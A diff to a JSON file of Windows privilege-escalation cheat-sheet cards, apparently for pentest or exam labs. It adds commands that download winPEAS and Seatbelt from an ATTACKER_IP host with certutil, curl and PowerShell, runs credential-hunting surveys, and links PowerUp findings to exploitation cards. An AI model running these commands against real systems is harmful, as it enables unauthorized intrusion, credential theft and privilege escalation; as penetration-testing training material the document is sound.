@@ -16749,16 +16749,24 @@
     "route": "evil-winrm / rev shell"
    },
    {
-    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/winPEASx64.exe -OutFile C:\\Windows\\Temp\\wp.exe\"",
-    "explanation": "The PowerShell form",
+    "cmd": "curl http://ATTACKER_IP:8081/winPEASx64.exe -o C:\\Windows\\Temp\\wp.exe",
+    "explanation": "curl.exe ships with Windows 10+. -o, not -OutFile: in cmd, curl is the real curl",
     "section": "TRANSFER",
     "route": "evil-winrm / rev shell",
     "fallback": true,
     "useWhen": "certutil is blocked or Defender deleted the file"
    },
    {
-    "cmd": "cmd /c \"dir C:\\Windows\\Temp\\wp.exe\"",
-    "explanation": "Not there = the download failed or Defender ate it. Running it anyway gives 'Error: 2' (file not found).",
+    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/winPEASx64.exe -OutFile C:\\Windows\\Temp\\wp.exe\"",
+    "explanation": "The PowerShell form",
+    "section": "TRANSFER",
+    "route": "evil-winrm / rev shell",
+    "fallback": true,
+    "useWhen": "curl is missing too (older than Windows 10)"
+   },
+   {
+    "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\wp.exe (echo OK) else (echo MISSING)\"",
+    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on C:\\Windows\\Temp can say File Not Found for a file that is there.",
     "section": "TRANSFER"
    },
    {
@@ -16799,8 +16807,8 @@
     "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil"
    },
    {
-    "cmd": "cmd /c \"dir C:\\Windows\\Temp\\PowerUp.ps1\"",
-    "explanation": "Not there = the download failed or Defender ate it. Running it anyway gives 'Error: 2' (file not found).",
+    "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\PowerUp.ps1 (echo OK) else (echo MISSING)\"",
+    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on C:\\Windows\\Temp can say File Not Found for a file that is there.",
     "section": "RUN",
     "route": "RDP",
     "fallback": true
@@ -16810,56 +16818,6 @@
     "explanation": "PowerUp Invoke-AllChecks from the copied file - service misconfigs and autologon creds",
     "section": "RUN",
     "route": "RDP",
-    "fallback": true
-   },
-   {
-    "cmd": "copy \\\\tsclient\\evil\\Seatbelt.exe C:\\Windows\\Temp\\sb.exe",
-    "explanation": "On the box: Seatbelt from the shared drive",
-    "section": "RUN",
-    "route": "RDP",
-    "fallback": true,
-    "useWhen": "you want a second, security-focused survey (Seatbelt)"
-   },
-   {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/Seatbelt.exe C:\\Windows\\Temp\\sb.exe",
-    "explanation": "Pull it over HTTP instead (python3 -m http.server 8081 in ~/evil)",
-    "section": "RUN",
-    "route": "RDP",
-    "fallback": true,
-    "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil"
-   },
-   {
-    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/Seatbelt.exe -OutFile C:\\Windows\\Temp\\sb.exe\"",
-    "explanation": "The PowerShell form",
-    "section": "RUN",
-    "route": "RDP",
-    "fallback": true
-   },
-   {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/Seatbelt.exe C:\\Windows\\Temp\\sb.exe",
-    "explanation": "Seatbelt from ~/evil (python3 -m http.server 8081 on Kali)",
-    "section": "RUN",
-    "route": "evil-winrm / rev shell",
-    "fallback": true
-   },
-   {
-    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/Seatbelt.exe -OutFile C:\\Windows\\Temp\\sb.exe\"",
-    "explanation": "The PowerShell form",
-    "section": "RUN",
-    "route": "evil-winrm / rev shell",
-    "fallback": true,
-    "useWhen": "certutil is blocked or Defender deleted the file"
-   },
-   {
-    "cmd": "cmd /c \"dir C:\\Windows\\Temp\\sb.exe\"",
-    "explanation": "Not there = the download failed or Defender ate it. Running it anyway gives 'Error: 2' (file not found).",
-    "section": "RUN",
-    "fallback": true
-   },
-   {
-    "cmd": "C:\\Windows\\Temp\\sb.exe -group=all",
-    "explanation": "Seatbelt -group=all - security-focused host survey",
-    "section": "RUN",
     "fallback": true
    },
    {
@@ -16884,12 +16842,72 @@
     "explanation": "Peasread 2.0 on the capture: token privileges, AlwaysInstallElevated, AutoLogon, unquoted and modifiable services, DLL hijack folders, PowerShell history and stored credentials first, each with the next command. It reads PowerShell and cmd captures that the PEASS-ng parsers crash on",
     "env": "kali",
     "section": "READ"
+   },
+   {
+    "cmd": "copy \\\\tsclient\\evil\\Seatbelt.exe C:\\Windows\\Temp\\sb.exe",
+    "explanation": "On the box: Seatbelt from the shared drive",
+    "section": "SEATBELT",
+    "route": "RDP"
+   },
+   {
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/Seatbelt.exe C:\\Windows\\Temp\\sb.exe",
+    "explanation": "Pull it over HTTP instead (python3 -m http.server 8081 in ~/evil)",
+    "section": "SEATBELT",
+    "route": "RDP",
+    "fallback": true,
+    "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil"
+   },
+   {
+    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/Seatbelt.exe -OutFile C:\\Windows\\Temp\\sb.exe\"",
+    "explanation": "The PowerShell form",
+    "section": "SEATBELT",
+    "route": "RDP",
+    "fallback": true
+   },
+   {
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/Seatbelt.exe C:\\Windows\\Temp\\sb.exe",
+    "explanation": "Seatbelt from ~/evil (python3 -m http.server 8081 on Kali)",
+    "section": "SEATBELT",
+    "route": "evil-winrm / rev shell"
+   },
+   {
+    "cmd": "curl http://ATTACKER_IP:8081/Seatbelt.exe -o C:\\Windows\\Temp\\sb.exe",
+    "explanation": "curl.exe ships with Windows 10+. -o, not -OutFile: in cmd, curl is the real curl",
+    "section": "SEATBELT",
+    "route": "evil-winrm / rev shell",
+    "fallback": true,
+    "useWhen": "certutil is blocked or Defender deleted the file"
+   },
+   {
+    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/Seatbelt.exe -OutFile C:\\Windows\\Temp\\sb.exe\"",
+    "explanation": "The PowerShell form",
+    "section": "SEATBELT",
+    "route": "evil-winrm / rev shell",
+    "fallback": true,
+    "useWhen": "curl is missing too (older than Windows 10)"
+   },
+   {
+    "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\sb.exe (echo OK) else (echo MISSING)\"",
+    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on C:\\Windows\\Temp can say File Not Found for a file that is there.",
+    "section": "SEATBELT"
+   },
+   {
+    "cmd": "C:\\Windows\\Temp\\sb.exe -group=user",
+    "explanation": "Your user's context: saved credentials, RDP/PuTTY sessions, interesting files, token privileges. Read it with the Seatbelt block on the reading card",
+    "section": "SEATBELT"
+   },
+   {
+    "cmd": "C:\\Windows\\Temp\\sb.exe -group=all",
+    "explanation": "Every Seatbelt check - thorough but noisy",
+    "section": "SEATBELT",
+    "fallback": true,
+    "useWhen": "-group=user found nothing and you want every check (thorough but noisy)"
    }
   ],
   "seeAlso": [
    {
     "id": "v4-wpe-read",
-    "title": "Reading winPEAS — what each finding means and where to go",
+    "title": "Reading winPEAS / PowerUp / Seatbelt — what each finding means and where to go",
     "why": "the output, section by section, routed to its card"
    }
   ],
@@ -16904,7 +16922,7 @@
   "kind": "check",
   "env": "windows",
   "workflow": true,
-  "title": "Reading winPEAS — what each finding means and where to go",
+  "title": "Reading winPEAS / PowerUp / Seatbelt — what each finding means and where to go",
   "description": "Two thousand lines of colour at hour five. Red is a confirmed misconfiguration, yellow is worth a look, green is information. Read the sections in this order; each line here names the card that exploits it. Mind the false friends at the end. Quicker on Kali: copy wp.txt back and run peasread wp.txt, which does this read for you.",
   "objective": "Turn a winPEAS dump into at most three leads, each on the card that exploits it, without reading the whole file.",
   "commands": [
@@ -16980,6 +16998,40 @@
     "cmd": "systeminfo | findstr /B /C:\"OS Name\" /C:\"OS Version\" /C:\"Hotfix\"",
     "explanation": "Old build and few hotfixes -> Windows kernel exploits, last resort. The false friend: winPEAS lists CVEs by build without checking the patch, and a wrong kernel exploit costs a revert",
     "env": "windows"
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "PowerUp: every finding prints an AbuseFunction line - that is the exact command that fixes it in your favour. Services, unquoted paths and AlwaysInstallElevated go to their cards",
+    "links": [
+     [
+      "v3-sa-38",
+      "Service misconfigurations"
+     ],
+     [
+      "v3-wpe-10",
+      "Unquoted service path"
+     ],
+     [
+      "v3-sa-42",
+      "AlwaysInstallElevated"
+     ]
+    ]
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "Seatbelt: context, not a direct privesc. Saved creds, RDP/PuTTY sessions and interesting files go to Password hunting; token privileges go to Potatoes",
+    "links": [
+     [
+      "v3-sa-41",
+      "Password hunting on Windows"
+     ],
+     [
+      "v3-sa-39",
+      "Token & privilege abuse (Potatoes)"
+     ]
+    ]
    }
   ],
   "expected": "Each findstr prints the matching lines with the section header above them, or nothing. Nothing from the first three commands and this box escalates through position (a localhost service, a task) or a kernel - or not at all, and the credential route from another host is the way.",
